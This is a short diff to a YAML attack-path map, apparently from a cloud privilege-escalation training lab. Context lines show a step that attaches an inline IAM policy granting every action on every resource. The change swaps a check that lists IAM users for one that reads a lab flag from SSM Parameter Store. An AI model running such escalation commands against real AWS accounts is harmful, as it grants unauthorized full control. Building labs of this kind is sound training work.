@@ -56,7 +56,7 @@ attackMap:
             --policy-name EscalatedAdminAccess
             --policy-document '{"Version":"2012-10-17","Statement":[{"Effect":"Allow","Action":"*","Resource":"*"}]}'
         - description: "Verify admin access by listing IAM users"
-          command: "aws iam list-users --max-items 3 --output table"
+          command: "aws ssm get-parameter --name /pathfinding-labs/flags/iam-011-to-admin --query 'Parameter.Value' --output text"
 
     - from: escalation-group
       to: starting-principal
